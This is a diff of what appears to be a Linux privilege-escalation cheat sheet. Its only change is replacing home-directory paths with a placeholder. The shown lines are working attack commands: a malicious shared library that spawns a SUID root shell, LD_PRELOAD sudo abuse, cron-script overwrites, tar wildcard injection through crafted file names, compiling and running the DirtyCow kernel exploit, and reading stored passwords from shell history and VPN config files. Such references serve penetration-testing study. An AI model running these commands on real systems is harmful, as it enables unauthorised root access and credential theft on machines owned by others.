@@ -169,8 +169,8 @@ sudo LD_PRELOAD=/tmp/priv.so apache2   # any allowed sudo binary
 strace /usr/local/bin/suid-binary 2>&1 | grep -i -E "open|access|no such file"
 
 # Create the missing .so
-mkdir -p /home/user/.config
-cat > /home/user/.config/libcalc.c << 'EOF'
+mkdir -p <WORKDIR>/.config
+cat > <WORKDIR>/.config/libcalc.c << 'EOF'
 #include <stdio.h>
 #include <stdlib.h>
 static void inject() __attribute__((constructor));
@@ -178,7 +178,7 @@ void inject() {
     system("cp /bin/bash /tmp/bash && chmod +s /tmp/bash && /tmp/bash -p");
 }
 EOF
-gcc -shared -o /home/user/.config/libcalc.so -fPIC /home/user/.config/libcalc.c
+gcc -shared -o <WORKDIR>/.config/libcalc.so -fPIC <WORKDIR>/.config/libcalc.c
 /usr/local/bin/suid-binary    # triggers .so load
 ```
 
@@ -245,11 +245,11 @@ chmod +x /path/to/cron_script.sh
 echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' >> /usr/local/bin/overwrite.sh
 /tmp/bash -p
 
-# Wildcard injection (tar in /home/user/)
-echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > /home/user/runme.sh
-chmod +x /home/user/runme.sh
-touch /home/user/--checkpoint=1
-touch '/home/user/--checkpoint-action=exec=sh runme.sh'
+# Wildcard injection (tar in <WORKDIR>/)
+echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > <WORKDIR>/runme.sh
+chmod +x <WORKDIR>/runme.sh
+touch <WORKDIR>/--checkpoint=1
+touch '<WORKDIR>/--checkpoint-action=exec=sh runme.sh'
 # Wait for cron tar with wildcard to run
 /tmp/bash -p
 ```
@@ -318,7 +318,7 @@ uname -a
 ./linux-exploit-suggester.sh
 
 # DirtyCow (CVE-2016-5195) — works on kernels 2.6.22 to 4.8.3
-gcc -pthread /home/user/tools/dirtycow/c0w.c -o c0w
+gcc -pthread <WORKDIR>/tools/dirtycow/c0w.c -o c0w
 ./c0w
 passwd   # trigger the exploit
 id       # should show root
@@ -447,7 +447,7 @@ cat ~/.bash_history | grep -i passw
 history
 
 # Config files
-cat /home/user/myvpn.ovpn
+cat <WORKDIR>/myvpn.ovpn
 cat /etc/openvpn/auth.txt
 cat ~/.irssi/config | grep -i passw
 
